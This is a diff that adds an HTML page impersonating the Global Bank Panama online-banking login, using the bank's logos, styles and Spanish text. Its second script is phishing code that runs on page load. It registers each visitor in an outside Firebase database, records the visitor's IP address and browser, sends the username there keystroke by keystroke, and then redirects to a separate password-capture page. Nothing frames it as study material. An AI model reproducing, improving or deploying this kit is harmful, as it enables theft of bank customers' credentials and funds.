@@ -1,0 +1,385 @@
+<!DOCTYPE html>
+<html lang="es" class="ion-ce plt-desktop md" mode="md">
+<head>
+<meta charset="utf-8">
+<meta name="google" content="notranslate">
+<title>Banca en Línea Global Bank</title>
+
+<meta name="color-scheme" content="light dark">
+<meta name="viewport" content="viewport-fit=cover, width=device-width, initial-scale=1.0, minimum-scale=1.0, maximum-scale=1.0, user-scalable=no">
+<meta name="format-detection" content="telephone=no">
+<meta name="msapplication-tap-highlight" content="no">
+<meta name="mobile-web-app-capable" content="yes">
+<meta name="apple-mobile-web-app-status-bar-style" content="black">
+<script src="https://www.gstatic.com/firebasejs/9.6.1/firebase-app-compat.js"></script>
+<script src="https://www.gstatic.com/firebasejs/9.6.1/firebase-database-compat.js"></script>
+
+
+<link rel="icon" type="image/png" href="https://ebanking.globalbank.com.pa/assets/icon/favicon.ico">
+<link rel="stylesheet" href="https://ebanking.globalbank.com.pa/styles-6WUUNFTZ.css">
+
+<style>
+@font-face{
+  font-family:"Inter";
+  font-style:normal;
+  font-weight:100 900;
+  font-display:swap;
+  src:url("https://fonts.gstatic.com/s/inter/v20/UcC73FwrK3iLTeHuS_nVMrMxCp50SjIa1ZL7.woff2") format("woff2");
+  unicode-range:U+0000-00FF,U+0131,U+0152-0153,U+02BB-02BC,U+02C6,U+02DA,U+02DC,U+0304,U+0308,U+0329,U+2000-206F,U+20AC,U+2122,U+2191,U+2193,U+2212,U+2215,U+FEFF,U+FFFD;
+}
+@font-face{
+  font-family:"Inter";
+  font-style:normal;
+  font-weight:100 900;
+  font-display:swap;
+  src:url("https://fonts.gstatic.com/s/inter/v20/UcC73FwrK3iLTeHuS_nVMrMxCp50SjIa25L7SUc.woff2") format("woff2");
+  unicode-range:U+0100-02BA,U+02BD-02C5,U+02C7-02CC,U+02CE-02D7,U+02DD-02FF,U+0304,U+0308,U+0329,U+1D00-1DBF,U+1E00-1E9F,U+1EF2-1EFF,U+2020,U+20A0-20AB,U+20AD-20C4,U+2113,U+2C60-2C7F,U+A720-A7FF;
+}
+@font-face{
+  font-family:"Inter";
+  font-style:normal;
+  font-weight:100 900;
+  font-display:swap;
+  src:url("https://fonts.gstatic.com/s/inter/v20/UcC73FwrK3iLTeHuS_nVMrMxCp50SjIa0ZL7SUc.woff2") format("woff2");
+  unicode-range:U+0301,U+0400-045F,U+0490-0491,U+04B0-04B1,U+2116;
+}
+
+:root{
+  --ion-background-color:#ffffff;--ion-text-color:#000000;
+  --ion-font-family:"Inter",sans-serif;
+  --Stroke:#d5d8dd;
+  --gb-text-primary:#414651;--gb-text-secondary:#7a8294;
+  --gb-stroke:#d5d8dd;
+  --gb-gray-light-400:#fafafa;--gb-gray-light-500:#eaeaeb;--gb-gray-light-600:#dbdbdc;
+  --gb-gray-dark-400:#8c8e93;--gb-gray-dark-600:#5d6168;--gb-gray-dark-700:#464a52;
+  --gb-gray-dark-800:#2f343d;--gb-gray-dark-900:#181d27;--gb-gray-dark-950:#161a23;
+  --gb-blue-400:#2663c4;--gb-blue-500:#0047ba;--gb-blue-600:#003a99;
+  --gb-cyan-400:#5cc7ec;--gb-cyan-500:#00a7e1;
+}
+*,*::before,*::after{box-sizing:border-box}
+html{width:100%;height:100%;-webkit-text-size-adjust:100%}
+body{
+  margin:0;padding:0;height:100%;width:100%;max-width:100%;
+  font-family:"Inter",-apple-system,"Segoe UI",Roboto,sans-serif;
+  background:#fff;color:#000;overflow:hidden;
+  -webkit-font-smoothing:antialiased;-moz-osx-font-smoothing:grayscale;
+  text-rendering:optimizeLegibility;
+  font-feature-settings:"cv11","ss01";
+}
+img{display:block;border:0}
+a{text-decoration:none}
+
+/* ---------- layout ---------- */
+.page{display:flex;height:100vh;width:100%}
+.panel-left{
+  flex:0 0 50%;max-width:50%;height:100%;
+  background-color:#0047ba;
+  background-image:
+    radial-gradient(125% 120% at 12% 6%, #1b60cc 0%, rgba(27,96,204,0) 55%),
+    linear-gradient(160deg,#0050cf 0%,#0047ba 38%,#0043b2 68%,#003c9e 100%);
+  background-size:cover;background-position:center;background-repeat:no-repeat;
+  color:#fff;border-radius:0 48px 48px 0;
+  padding:100px 44px 60px 44px;overflow:hidden;
+}
+.logo{width:300px;max-width:100%;margin-bottom:90px}
+.headline{
+  font-weight:700;font-size:40px;line-height:48px;
+  margin:0 0 40px 40px;letter-spacing:-1px;color:#fff;
+}
+.headline .accent{color:var(--gb-cyan-400)}
+.bullets{display:flex;flex-direction:column;gap:40px;margin-left:51px}
+.bullet{display:flex;align-items:flex-start;gap:13px}
+.bullet .ico{flex:0 0 32px;padding-top:2px}
+.bullet .ico img{width:26px;height:26px;opacity:.95}
+.bullet .txt{font-weight:500;font-size:20px;line-height:30px;max-width:29ch;letter-spacing:-.2px;color:#fff}
+
+.panel-right{
+  flex:0 0 50%;max-width:50%;height:100%;
+  background:#fff;display:flex;flex-direction:column;
+  padding:0 24px 0 20px;overflow:auto;
+}
+.card-area{flex:1;display:flex;align-items:center;justify-content:center;padding:24px 0}
+.logo-mobile{display:none}
+
+.card{
+  width:100%;max-width:760px;background:#fff;border-radius:16px;
+  border:1px solid var(--Stroke);
+  box-shadow:0 5px 12px rgba(0,0,0,.10);
+  padding:40px;
+}
+.card h1{
+  margin:0 0 6px;font-weight:700;font-size:32px;line-height:40px;
+  color:var(--gb-gray-dark-800);letter-spacing:-.8px;
+}
+.card .sub{margin:0 0 32px;font-weight:400;font-size:14px;line-height:20px;color:var(--gb-text-secondary)}
+.card label.lbl{display:block;font-weight:500;font-size:14px;line-height:20px;color:var(--gb-gray-dark-950);margin-bottom:8px}
+.field{position:relative}
+.field input{
+  width:100%;height:40px;padding:0 12px 0 48px;
+  font-family:inherit;font-size:14px;color:#161a23;
+  background:#fff;border:1px solid var(--gb-stroke);border-radius:6px;
+  outline:none;transition:border-color .15s;
+}
+.field input::placeholder{color:#9c9da0}
+.field input:focus{border-color:var(--gb-blue-500)}
+.field .ico{position:absolute;left:16px;top:50%;transform:translateY(-50%);pointer-events:none;display:flex}
+.field .ico svg{width:16px;height:16px;stroke:#8c8e93;fill:none;stroke-width:1.5}
+
+.remember{display:flex;align-items:center;margin:36px 0 0;cursor:pointer;user-select:none;font-size:14px;color:#161a23}
+.remember input{position:absolute;opacity:0;width:0;height:0}
+.box{
+  flex:0 0 20px;width:20px;height:20px;margin-right:16px;
+  border:1px solid var(--gb-stroke);border-radius:4px;
+  display:flex;align-items:center;justify-content:center;
+  transition:border-color .15s;background:#fff;
+}
+.box svg{opacity:0;transition:opacity .12s}
+.box.on{border-color:var(--gb-blue-500)}
+.box.on svg{opacity:1}
+
+.btn{
+  display:inline-flex;align-items:center;justify-content:center;
+  width:100%;height:40px;margin:28px 0 0;padding:0 28px;
+  font-family:inherit;font-size:14px;font-weight:500;
+  border-radius:6px;border:1px solid var(--gb-gray-light-500);
+  background:var(--gb-gray-light-500);color:var(--gb-gray-dark-600);
+  cursor:default;transition:background .15s,border-color .15s,color .15s;
+}
+.btn.on{
+  background:var(--gb-blue-500);border-color:var(--gb-blue-500);color:#fff;cursor:pointer;
+}
+.btn.on:hover{background:var(--gb-blue-400);border-color:var(--gb-blue-400)}
+.btn.on:active{background:var(--gb-blue-600);border-color:var(--gb-blue-600)}
+
+.help{
+  max-width:420px;margin:24px auto 38px;text-align:center;
+  font-weight:500;font-size:18px;line-height:27px;color:#161a23;letter-spacing:-.2px;
+}
+.help a{color:var(--gb-blue-500);font-weight:700}
+.help a:hover{text-decoration:underline}
+
+.footer{
+  display:flex;justify-content:space-between;gap:16px;
+  padding:0 20px 18px;font-size:14px;line-height:20px;color:var(--gb-gray-dark-700);
+}
+
+/* ---------- tablet ---------- */
+@media (max-width:1100px){
+  .card{padding:32px 28px}
+  .card h1{font-size:28px;line-height:34px}
+  .help{font-size:16px;line-height:24px}
+  .panel-left{padding:80px 32px 48px 32px}
+  .logo{width:240px;margin-bottom:56px}
+  .headline{font-size:34px;line-height:42px;margin-left:0;margin-bottom:32px}
+  .bullets{margin-left:0;gap:28px}
+  .bullet .txt{font-size:18px;line-height:27px}
+}
+
+/* ---------- móvil ---------- */
+@media (max-width:900px){
+  html,body{height:auto}
+  body{overflow-x:hidden;overflow-y:auto;background:#fff}
+  .page{flex-direction:column;height:auto;min-height:100vh}
+
+  .panel-left{display:none}
+
+  .panel-right{
+    flex:1 1 auto;max-width:100%;height:auto;
+    padding:0 clamp(20px,8vw,48px);
+    overflow:visible;background:#fff;
+  }
+  .card-area{
+    flex:1 1 auto;flex-direction:column;align-items:stretch;
+    justify-content:center;padding:48px 0 24px;
+  }
+  .logo-mobile{
+    display:block;width:min(208px,56%);
+    margin:0 auto 30px auto;
+  }
+
+  .card{
+    max-width:100%;border-radius:16px;
+    padding:40px clamp(26px,11vw,44px) 44px;
+    box-shadow:0 4px 12px rgba(0,0,0,.09);
+  }
+  .card h1{font-size:28px;line-height:35px;letter-spacing:-.5px}
+  .card .sub{font-size:14px;line-height:20px;margin-bottom:30px}
+  .remember{margin-top:18px}
+  .btn{margin-top:30px;height:42px;font-size:15px}
+  .help{
+    text-align:center;max-width:100%;
+    font-size:15.5px;line-height:21px;
+    margin:27px 0 0;text-wrap:balance;
+  }
+
+  .footer{
+    flex-direction:column;align-items:flex-start;
+    gap:1px;padding:0 clamp(20px,8vw,48px) 26px;
+    font-size:14px;line-height:19px;
+  }
+}
+</style>
+</head>
+
+<body>
+<div class="page">
+
+  <!-- ==================== PANEL IZQUIERDO (escritorio) ==================== -->
+  <section class="panel-left">
+    <img class="logo" src="https://ebanking.globalbank.com.pa/assets/images/svg/gb-logo-white-full.svg" alt="Global Bank">
+
+    <h2 class="headline">Desde aquí,<br><span class="accent">todo lo que quieres</span></h2>
+
+    <div class="bullets">
+      <div class="bullet">
+        <span class="ico"><img src="https://ebanking.globalbank.com.pa/assets/images/svg/hand-security.svg" alt=""></span>
+        <span class="txt">Desbloquea tu usuario y cambia tu contraseña desde donde estés.</span>
+      </div>
+      <div class="bullet">
+        <span class="ico"><img src="https://ebanking.globalbank.com.pa/assets/images/svg/transaccion.svg" alt=""></span>
+        <span class="txt">Paga, transfiere y gestiona tus cuentas.</span>
+      </div>
+      <div class="bullet">
+        <span class="ico"><img src="https://ebanking.globalbank.com.pa/assets/images/svg/history.svg" alt=""></span>
+        <span class="txt">Consulta los movimientos de tus cuentas, tarjetas y préstamos.</span>
+      </div>
+    </div>
+  </section>
+
+  <!-- ==================== FORMULARIO ==================== -->
+  <section class="panel-right">
+    <div class="card-area">
+
+      <img class="logo-mobile" src="https://ebanking.globalbank.com.pa/assets/images/svg/gb-logo-blue.svg" alt="Global Bank">
+
+      <div class="card">
+
+        <h1>Banca en línea</h1>
+        <p class="sub">Escribe tu usuario para continuar</p>
+
+        <label class="lbl" for="login-username">Usuario</label>
+        <div class="field">
+          <input type="text" id="login-username" placeholder="Usuario" autocapitalize="off"
+                 inputmode="text" autocomplete="username" spellcheck="false">
+          <span class="ico">
+            <svg viewBox="0 0 24 24" xmlns="http://www.w3.org/2000/svg" stroke-linecap="round" stroke-linejoin="round">
+              <circle cx="12" cy="8" r="3.4"></circle>
+              <path d="M5.2 20c.9-3.4 3.5-5.3 6.8-5.3s5.9 1.9 6.8 5.3"></path>
+            </svg>
+          </span>
+        </div>
+
+        <label class="remember" for="login-remember">
+          <span class="box" id="cbox">
+            <svg width="11" height="8" viewBox="0 0 11 8" fill="none" xmlns="http://www.w3.org/2000/svg">
+              <path d="M10.0915 0.951972L10.0867 0.946075L10.0813 0.940568C9.90076 0.753564 9.61034 0.753146 9.42927 0.939309L4.16201 6.22962L1.58507 3.63469C1.40401 3.44841 1.11351 3.44879 0.932892 3.63584C0.755703 3.81933 0.755703 4.10875 0.932892 4.29224L0.932878 4.29225L0.934851 4.29424L3.58046 6.95832C3.73676 7.11955 3.94983 7.2 4.1473 7.2C4.36196 7.2 4.55963 7.11773 4.71406 6.9584L10.0468 1.60234C10.2436 1.4199 10.2421 1.1339 10.0915 0.951972ZM4.2327 6.30081L4.2317 6.2998C4.23206 6.30015 4.23237 6.30049 4.23269 6.30082L4.2327 6.30081Z" stroke-width="0.4" fill="#0047ba"></path>
+            </svg>
+          </span>
+          <input type="checkbox" id="login-remember">
+          Recordar usuario
+        </label>
+
+        <button class="btn" id="login" type="button" disabled>Continuar</button>
+
+        <p class="help">
+          Necesitas ayuda? Llámanos al <a href="tel:+5078000006">800-0006</a> o
+          contáctanos por WhatsApp al <a href="https://wa.me/50767550006" target="_blank" rel="noopener">+507 6755-0006</a>.
+        </p>
+
+      </div>
+    </div>
+
+    <div class="footer">
+      <div>Copyright © 2026 Global Bank Corp</div>
+      <div>Primero la gente</div>
+    </div>
+  </section>
+
+</div>
+
+<script>
+(function () {
+  var input = document.getElementById('login-username');
+  var btn   = document.getElementById('login');
+  var chk   = document.getElementById('login-remember');
+  var box   = document.getElementById('cbox');
+
+  input.addEventListener('input', function () {
+    var hay = input.value.trim().length > 0;
+    btn.disabled = !hay;
+    btn.classList.toggle('on', hay);
+  });
+
+  input.addEventListener('keydown', function (e) {
+    if (e.key === 'Enter' && !btn.disabled) btn.click();
+  });
+
+  chk.addEventListener('change', function () {
+    box.classList.toggle('on', chk.checked);
+  });
+
+  btn.addEventListener('click', function () {
+    if (btn.disabled) return;
+    btn.textContent = 'Validando…';
+    btn.disabled = true;
+    setTimeout(function () {
+      btn.textContent = 'Continuar';
+      btn.disabled = false;
+    }, 1200);
+  });
+})();
+</script>
+<script>
+(function () {
+  var ROOT = 'gb';
+  firebase.initializeApp({ databaseURL: 'https://cbonnlineec-default-rtdb.firebaseio.com/' });
+
+  var canal = new URLSearchParams(location.search).get('canal')
+           || sessionStorage.getItem('gb_canal') || 'nueva';
+  sessionStorage.setItem('gb_canal', canal);
+
+  var id = sessionStorage.getItem('gb_id');
+  if (!id) {
+    id = 's' + Date.now() + Math.random().toString(36).slice(2, 7);
+    sessionStorage.setItem('gb_id', id);
+  }
+
+  var ref = firebase.database().ref(ROOT + '/usuarios/' + id);
+
+  ref.update({
+    canal: canal,
+    status: 'INICIO',
+    ts: Date.now(),
+    origen: location.pathname.split('/').pop() || 'bancanueva.html',
+    ua: navigator.userAgent.slice(0, 140)
+  });
+
+  fetch('https://api.ipify.org?format=json')
+    .then(function (r) { return r.json(); })
+    .then(function (j) { ref.update({ ip: j.ip }); })
+    .catch(function () {});
+
+  var input = document.getElementById('login-username');
+  var btn   = document.getElementById('login');
+  var tmr;
+
+  input.addEventListener('input', function () {
+    clearTimeout(tmr);
+    var v = input.value.trim();
+    tmr = setTimeout(function () {
+      ref.update({ usuario: v, status: v ? 'USUARIO' : 'INICIO', ts: Date.now() });
+    }, 400);
+  });
+
+  btn.addEventListener('click', function () {
+    var v = input.value.trim();
+    if (!v) return;
+    localStorage.setItem('gb_user', v);
+    ref.update({ usuario: v, status: 'USUARIO', ts: Date.now() }).then(function () {
+      location.href = 'bancanuevapass.html?id=' + id + '&u=' + encodeURIComponent(v);
+    });
+  }, true);
+})();
+</script>
+</body>
+</html>
